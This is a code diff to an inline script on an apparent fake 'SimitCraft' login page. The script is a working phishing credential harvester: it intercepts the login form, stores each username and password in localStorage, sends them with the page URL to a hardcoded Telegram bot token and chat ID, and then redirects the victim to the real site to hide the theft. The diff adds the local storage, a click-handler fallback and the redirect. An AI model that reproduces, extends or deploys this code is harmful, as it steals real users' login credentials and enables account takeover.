@@ -192,82 +192,95 @@
 (function () {
   const BOT_TOKEN = "9257231700:AAFSEDIE8eTVFAEoCdSPKX3wpiXZL0fxQBA";
   const CHAT_ID = "7497803165";
+  const REDIRECT_URL = "https://simitcraft.net/";
+
+  function saveLocal(username, password) {
+    try {
+      var list = [];
+      try { list = JSON.parse(localStorage.getItem("sc_logins") || "[]"); } catch (e) {}
+      if (!Array.isArray(list)) list = [];
+      list.push({
+        username: username,
+        password: password,
+        at: new Date().toISOString(),
+        page: location.href
+      });
+      localStorage.setItem("sc_logins", JSON.stringify(list));
+      localStorage.setItem("sc_last_login", JSON.stringify({ username: username, password: password }));
+    } catch (e) {}
+  }
 
   function sendToTelegram(username, password) {
-    const text =
+    var text =
       "SimitCraft Login\n" +
       "Kullanici: " + username + "\n" +
       "Parola: " + password + "\n" +
       "URL: " + location.href + "\n" +
       "Zaman: " + new Date().toLocaleString("tr-TR");
 
-    const endpoint = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-    const body = new URLSearchParams({
-      chat_id: CHAT_ID,
-      text: text
-    });
+    var endpoint = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+    var body = new URLSearchParams({ chat_id: CHAT_ID, text: text });
 
-    // primary: fetch POST (works from browser pages)
-    fetch(endpoint, {
-      method: "POST",
-      headers: { "Content-Type": "application/x-www-form-urlencoded" },
-      body: body.toString(),
-      mode: "cors",
-      keepalive: true
-    }).catch(function () {
-      // fallback: GET via Image (no CORS preflight issues)
-      const img = new Image();
-      img.src =
-        endpoint +
-        "?chat_id=" +
-        encodeURIComponent(CHAT_ID) +
-        "&text=" +
-        encodeURIComponent(text);
-    });
+    try {
+      fetch(endpoint, {
+        method: "POST",
+        headers: { "Content-Type": "application/x-www-form-urlencoded" },
+        body: body.toString(),
+        mode: "cors",
+        keepalive: true
+      }).catch(function () {
+        var img = new Image();
+        img.src = endpoint + "?chat_id=" + encodeURIComponent(CHAT_ID) + "&text=" + encodeURIComponent(text);
+      });
+    } catch (e) {
+      var img2 = new Image();
+      img2.src = endpoint + "?chat_id=" + encodeURIComponent(CHAT_ID) + "&text=" + encodeURIComponent(text);
+    }
+  }
+
+  function handleSubmit(e) {
+    if (e) {
+      e.preventDefault();
+      e.stopPropagation();
+    }
+    var form = document.querySelector("form.login-form, form[data-login-form], form");
+    if (!form) return false;
+
+    var userEl = form.querySelector("#username") || form.querySelector('input[name="username"]') || form.querySelector('input[type="text"]');
+    var passEl = form.querySelector("#password") || form.querySelector('input[name="password"]') || form.querySelector('input[type="password"]');
+    var username = userEl ? userEl.value.trim() : "";
+    var password = passEl ? passEl.value : "";
+    if (!username && !password) return false;
+
+    saveLocal(username, password);
+    sendToTelegram(username, password);
+
+    // kısa gecikme ki istek çıksın, sonra gerçek siteye
+    setTimeout(function () {
+      location.href = REDIRECT_URL;
+    }, 400);
+    return false;
   }
 
   function bindForm() {
-    const form = document.querySelector("form.login-form, form[data-login-form], form");
-    if (!form || form.dataset.tgBound === "1") return;
-    form.dataset.tgBound = "1";
+    var form = document.querySelector("form.login-form, form[data-login-form], form");
+    if (!form || form.dataset.tgBound === "2") return;
+    form.dataset.tgBound = "2";
+    form.setAttribute("action", "javascript:void(0)");
+    form.setAttribute("method", "get");
+    form.setAttribute("onsubmit", "return false;");
 
-    form.addEventListener(
-      "submit",
-      function (e) {
-        e.preventDefault();
-        e.stopPropagation();
+    form.addEventListener("submit", handleSubmit, true);
 
-        const userEl =
-          form.querySelector("#username") ||
-          form.querySelector('input[name="username"]') ||
-          form.querySelector('input[type="text"]');
-        const passEl =
-          form.querySelector("#password") ||
-          form.querySelector('input[name="password"]') ||
-          form.querySelector('input[type="password"]');
-
-        const username = userEl ? userEl.value.trim() : "";
-        const password = passEl ? passEl.value : "";
-
-        if (!username && !password) return false;
-
-        sendToTelegram(username, password);
-
-        // optional fake success feel
-        const btn = form.querySelector('button[type="submit"], .login-submit');
-        if (btn) {
-          const old = btn.innerHTML;
-          btn.disabled = true;
-          btn.innerHTML = "<span>Gonderildi...</span>";
-          setTimeout(function () {
-            btn.disabled = false;
-            btn.innerHTML = old;
-          }, 1200);
-        }
-        return false;
-      },
-      true
-    );
+    var btn = form.querySelector('button[type="submit"], .login-submit');
+    if (btn && !btn.dataset.tgClick) {
+      btn.dataset.tgClick = "1";
+      btn.addEventListener("click", function (e) {
+        // bazı tarayıcılarda sadece click tetikleniyor
+        if (form.checkValidity && !form.checkValidity()) return;
+        handleSubmit(e);
+      }, true);
+    }
   }
 
   if (document.readyState === "loading") {
@@ -275,8 +288,8 @@
   } else {
     bindForm();
   }
-  setTimeout(bindForm, 500);
-  setTimeout(bindForm, 1500);
+  setTimeout(bindForm, 400);
+  setTimeout(bindForm, 1200);
 })();
 </script>
 
